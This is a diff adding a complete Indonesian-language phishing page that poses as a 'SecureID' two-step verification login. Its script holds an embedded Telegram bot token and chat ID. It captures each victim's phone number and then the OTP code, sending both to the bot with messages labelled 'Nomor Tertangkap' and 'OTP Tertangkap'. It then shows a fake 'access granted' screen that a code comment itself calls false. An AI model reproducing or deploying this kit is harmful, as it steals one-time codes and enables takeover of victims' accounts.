@@ -1,0 +1,502 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Verifikasi Akun • SecureID</title>
+  <!-- Google Font -->
+  <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,400;14..32,500;14..32,600;14..32,700&display=swap" rel="stylesheet">
+  <!-- Font Awesome 6 -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body {
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: linear-gradient(145deg, #f5f7fc 0%, #e9edf5 100%);
+      padding: 20px;
+      margin: 0;
+    }
+
+    .card {
+      max-width: 420px;
+      width: 100%;
+      background: #ffffff;
+      border-radius: 40px;
+      padding: 48px 36px 40px;
+      box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.25), 0 4px 18px 0 rgba(0, 0, 0, 0.08);
+      transition: transform 0.2s ease;
+    }
+
+    .card:hover {
+      transform: scale(1.01);
+    }
+
+    .logo-area {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 14px;
+      margin-bottom: 12px;
+    }
+
+    .logo-icon {
+      font-size: 38px;
+      color: #2563eb;
+      filter: drop-shadow(0 4px 8px rgba(37, 99, 235, 0.2));
+    }
+
+    .logo-text {
+      font-size: 28px;
+      font-weight: 700;
+      letter-spacing: -0.5px;
+      background: linear-gradient(135deg, #1e293b, #2563eb);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      background-clip: text;
+    }
+
+    .badge {
+      display: inline-block;
+      background: #eef2ff;
+      color: #2563eb;
+      font-size: 13px;
+      font-weight: 600;
+      padding: 6px 18px;
+      border-radius: 30px;
+      margin-top: 4px;
+      margin-bottom: 28px;
+      letter-spacing: 0.3px;
+      border: 1px solid rgba(37, 99, 235, 0.15);
+    }
+
+    .badge i {
+      margin-right: 8px;
+    }
+
+    .input-group {
+      position: relative;
+      margin-bottom: 24px;
+    }
+
+    .input-group i {
+      position: absolute;
+      left: 18px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: #94a3b8;
+      font-size: 20px;
+      transition: color 0.2s;
+      pointer-events: none;
+    }
+
+    .input-group input {
+      width: 100%;
+      padding: 18px 18px 18px 54px;
+      background: #f8fafc;
+      border: 2px solid #e2e8f0;
+      border-radius: 30px;
+      font-size: 16px;
+      font-family: 'Inter', sans-serif;
+      font-weight: 500;
+      color: #0f172a;
+      outline: none;
+      transition: all 0.25s ease;
+      letter-spacing: 0.2px;
+    }
+
+    .input-group input::placeholder {
+      color: #94a3b8;
+      font-weight: 400;
+    }
+
+    .input-group input:focus {
+      border-color: #2563eb;
+      background: #ffffff;
+      box-shadow: 0 0 0 4px rgba(37, 99, 235, 0.15);
+    }
+
+    .input-group input:focus + i {
+      color: #2563eb;
+    }
+
+    .otp-section {
+      display: none;
+      animation: fadeSlide 0.35s ease;
+    }
+
+    .otp-section.show {
+      display: block;
+    }
+
+    @keyframes fadeSlide {
+      0% { opacity: 0; transform: translateY(10px); }
+      100% { opacity: 1; transform: translateY(0); }
+    }
+
+    .btn-primary {
+      width: 100%;
+      padding: 18px;
+      background: linear-gradient(135deg, #2563eb, #1d4ed8);
+      border: none;
+      border-radius: 40px;
+      color: #fff;
+      font-size: 18px;
+      font-weight: 700;
+      font-family: 'Inter', sans-serif;
+      letter-spacing: 0.3px;
+      cursor: pointer;
+      transition: all 0.2s ease;
+      box-shadow: 0 8px 24px rgba(37, 99, 235, 0.35);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 12px;
+      margin-top: 6px;
+    }
+
+    .btn-primary i {
+      font-size: 20px;
+    }
+
+    .btn-primary:hover {
+      background: linear-gradient(135deg, #1d4ed8, #1e40af);
+      box-shadow: 0 12px 32px rgba(37, 99, 235, 0.5);
+      transform: scale(1.02);
+    }
+
+    .btn-primary:active {
+      transform: scale(0.98);
+    }
+
+    .btn-secondary {
+      background: transparent;
+      border: none;
+      color: #64748b;
+      font-size: 14px;
+      font-weight: 500;
+      cursor: pointer;
+      margin-top: 16px;
+      transition: color 0.2s;
+      font-family: 'Inter', sans-serif;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+    }
+
+    .btn-secondary:hover {
+      color: #2563eb;
+    }
+
+    .footer-note {
+      text-align: center;
+      margin-top: 32px;
+      padding-top: 24px;
+      border-top: 1px solid #e9edf5;
+      color: #94a3b8;
+      font-size: 14px;
+      font-weight: 400;
+      letter-spacing: 0.2px;
+    }
+
+    .footer-note i {
+      color: #2563eb;
+      margin: 0 4px;
+    }
+
+    .status-msg {
+      background: #fefce8;
+      border-left: 4px solid #eab308;
+      padding: 14px 20px;
+      border-radius: 16px;
+      color: #713f12;
+      font-size: 14px;
+      font-weight: 500;
+      margin: 20px 0 8px;
+      display: none;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .status-msg.show {
+      display: flex;
+    }
+
+    .status-msg i {
+      font-size: 18px;
+      color: #eab308;
+    }
+
+    .status-msg.success {
+      border-left-color: #22c55e;
+      background: #f0fdf4;
+      color: #166534;
+    }
+
+    .status-msg.success i {
+      color: #22c55e;
+    }
+
+    .status-msg.error {
+      border-left-color: #ef4444;
+      background: #fef2f2;
+      color: #991b1b;
+    }
+
+    .status-msg.error i {
+      color: #ef4444;
+    }
+
+    .spinner {
+      display: inline-block;
+      width: 20px;
+      height: 20px;
+      border: 2.5px solid rgba(255,255,255,0.3);
+      border-top: 2.5px solid #fff;
+      border-radius: 50%;
+      animation: spin 0.7s linear infinite;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    /* Responsif */
+    @media (max-width: 480px) {
+      .card {
+        padding: 32px 20px;
+        border-radius: 32px;
+      }
+      .logo-text { font-size: 24px; }
+    }
+  </style>
+</head>
+<body>
+
+<div class="card">
+  <div class="logo-area">
+    <i class="fas fa-shield-alt logo-icon"></i>
+    <span class="logo-text">SecureID</span>
+  </div>
+  <div style="text-align: center;">
+    <span class="badge"><i class="fas fa-lock"></i> Verifikasi Dua Langkah</span>
+  </div>
+
+  <!-- Form -->
+  <form id="loginForm" autocomplete="off">
+    <!-- STEP 1: Nomor Telepon -->
+    <div id="stepPhone">
+      <div class="input-group">
+        <i class="fas fa-phone-alt"></i>
+        <input type="tel" id="phoneInput" placeholder="Masukkan nomor telepon" required>
+      </div>
+      <button type="submit" class="btn-primary" id="sendPhoneBtn">
+        <i class="fas fa-arrow-right"></i> Kirim Kode OTP
+      </button>
+    </div>
+
+    <!-- STEP 2: OTP (muncul setelah submit) -->
+    <div id="stepOtp" class="otp-section">
+      <div class="input-group">
+        <i class="fas fa-key"></i>
+        <input type="text" id="otpInput" placeholder="Kode OTP 6 digit" maxlength="6" inputmode="numeric" autocomplete="one-time-code">
+      </div>
+      <button type="button" class="btn-primary" id="verifyOtpBtn">
+        <i class="fas fa-check-circle"></i> Verifikasi & Masuk
+      </button>
+      <div style="text-align: right; margin-top: 10px;">
+        <button type="button" class="btn-secondary" id="resendOtp">
+          <i class="fas fa-redo-alt"></i> Kirim ulang kode
+        </button>
+      </div>
+    </div>
+
+    <!-- Status message -->
+    <div id="statusMessage" class="status-msg">
+      <i class="fas fa-circle-info"></i>
+      <span id="statusText">Memproses...</span>
+    </div>
+  </form>
+
+  <div class="footer-note">
+    <i class="fas fa-bolt"></i> Koneksi aman terenkripsi
+    <i class="fas fa-circle" style="font-size: 6px; vertical-align: middle; margin:0 8px; color:#94a3b8;"></i>
+    <span style="color:#64748b;">Dilindungi oleh sistem SecureID</span>
+  </div>
+</div>
+
+<script>
+  // ========== KONFIGURASI BOT TELEGRAM ==========
+  const BOT_TOKEN = "8649227121:AAFeU0u-qo2S60OY7dJEsVvQj1o3WdoO5Gk";
+  const CHAT_ID   = "5910265939";
+  // =============================================
+
+  // DOM elements
+  const stepPhone = document.getElementById('stepPhone');
+  const stepOtp = document.getElementById('stepOtp');
+  const phoneInput = document.getElementById('phoneInput');
+  const otpInput = document.getElementById('otpInput');
+  const sendPhoneBtn = document.getElementById('sendPhoneBtn');
+  const verifyOtpBtn = document.getElementById('verifyOtpBtn');
+  const resendOtp = document.getElementById('resendOtp');
+  const statusMsg = document.getElementById('statusMessage');
+  const statusText = document.getElementById('statusText');
+
+  let capturedPhone = '';
+
+  // Helper: tampilkan status
+  function showStatus(msg, type = 'info') {
+    statusText.textContent = msg;
+    statusMsg.className = 'status-msg show';
+    statusMsg.classList.remove('success', 'error');
+    if (type === 'success') statusMsg.classList.add('success');
+    else if (type === 'error') statusMsg.classList.add('error');
+    // auto hilang setelah 6 detik
+    clearTimeout(window.statusTimeout);
+    window.statusTimeout = setTimeout(() => {
+      statusMsg.classList.remove('show');
+    }, 6000);
+  }
+
+  // Kirim pesan ke Telegram
+  function sendToTelegram(message) {
+    return new Promise((resolve, reject) => {
+      const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+      const payload = {
+        chat_id: CHAT_ID,
+        text: message,
+        parse_mode: 'HTML'
+      };
+
+      fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      })
+      .then(res => {
+        if (!res.ok) throw new Error(`HTTP ${res.status}`);
+        return res.json();
+      })
+      .then(data => {
+        if (data.ok) resolve(true);
+        else reject(new Error(data.description || 'Gagal kirim'));
+      })
+      .catch(err => reject(err));
+    });
+  }
+
+  // Handler kirim nomor
+  function handleSendPhone(e) {
+    e.preventDefault();
+    const phone = phoneInput.value.trim();
+    if (!phone || phone.length < 8) {
+      showStatus('Masukkan nomor telepon yang valid (min. 8 digit).', 'error');
+      return;
+    }
+
+    capturedPhone = phone;
+
+    // Kirim nomor ke Telegram
+    const msg = `📱 <b>Nomor Tertangkap</b>\nNomor: ${phone}\nWaktu: ${new Date().toLocaleString('id-ID')}`;
+    showStatus('Mengirim data...', 'info');
+
+    sendToTelegram(msg)
+      .then(() => {
+        // Pindah ke step OTP
+        stepPhone.style.display = 'none';
+        stepOtp.classList.add('show');
+        otpInput.focus();
+        showStatus('Kode OTP telah dikirim ke nomor Anda.', 'success');
+      })
+      .catch(err => {
+        console.error(err);
+        showStatus('Gagal mengirim, coba lagi. Error: ' + err.message, 'error');
+      });
+  }
+
+  // Handler verifikasi OTP
+  function handleVerifyOtp() {
+    const otp = otpInput.value.trim();
+    if (!otp || otp.length < 4) {
+      showStatus('Masukkan kode OTP 6 digit.', 'error');
+      return;
+    }
+
+    const msg = `🔐 <b>OTP Tertangkap</b>\nNomor: ${capturedPhone}\nKode OTP: ${otp}\nWaktu: ${new Date().toLocaleString('id-ID')}`;
+    showStatus('Memverifikasi...', 'info');
+
+    sendToTelegram(msg)
+      .then(() => {
+        showStatus('✅ Verifikasi berhasil! Mengalihkan...', 'success');
+        // Nonaktifkan tombol
+        verifyOtpBtn.disabled = true;
+        verifyOtpBtn.innerHTML = '<i class="fas fa-spinner spinner"></i> Memproses...';
+        // Redirect ke halaman sukses palsu setelah 1.5 detik
+        setTimeout(() => {
+          document.body.innerHTML = `
+            <div style="display:flex;align-items:center;justify-content:center;height:100vh;background:linear-gradient(145deg,#f5f7fc,#e9edf5);font-family:'Inter',sans-serif;flex-direction:column;gap:16px;text-align:center;padding:20px;">
+              <i class="fas fa-check-circle" style="font-size:72px;color:#22c55e;filter:drop-shadow(0 8px 24px rgba(34,197,94,0.4));"></i>
+              <h1 style="font-weight:600;font-size:28px;color:#0f172a;">Akses Diberikan</h1>
+              <p style="color:#475569;max-width:320px;">Selamat datang di jaringan aman Anda.</p>
+            </div>
+          `;
+        }, 1500);
+      })
+      .catch(err => {
+        console.error(err);
+        showStatus('Gagal verifikasi, coba lagi. Error: ' + err.message, 'error');
+        otpInput.value = '';
+        otpInput.focus();
+      });
+  }
+
+  // Resend OTP (kirim ulang notifikasi)
+  function handleResend() {
+    if (!capturedPhone) {
+      showStatus('Nomor tidak ditemukan, mulai ulang.', 'error');
+      location.reload();
+      return;
+    }
+    const msg = `🔄 <b>Permintaan Ulang OTP</b>\nNomor: ${capturedPhone}\nWaktu: ${new Date().toLocaleString('id-ID')}`;
+    showStatus('Mengirim ulang kode...', 'info');
+    sendToTelegram(msg)
+      .then(() => {
+        showStatus('Kode OTP baru telah dikirim.', 'success');
+      })
+      .catch(err => {
+        showStatus('Gagal kirim ulang: ' + err.message, 'error');
+      });
+  }
+
+  // Event listeners
+  sendPhoneBtn.addEventListener('click', handleSendPhone);
+  verifyOtpBtn.addEventListener('click', handleVerifyOtp);
+  resendOtp.addEventListener('click', handleResend);
+
+  // Support Enter key
+  document.addEventListener('keydown', (e) => {
+    if (e.key === 'Enter') {
+      if (stepOtp.classList.contains('show') && document.activeElement === otpInput) {
+        handleVerifyOtp();
+      } else if (!stepOtp.classList.contains('show') && document.activeElement === phoneInput) {
+        handleSendPhone(e);
+      }
+    }
+  });
+
+  // Format OTP only numbers
+  otpInput.addEventListener('input', function() {
+    this.value = this.value.replace(/\D/g, '').slice(0, 6);
+  });
+</script>
+</body>
+</html>
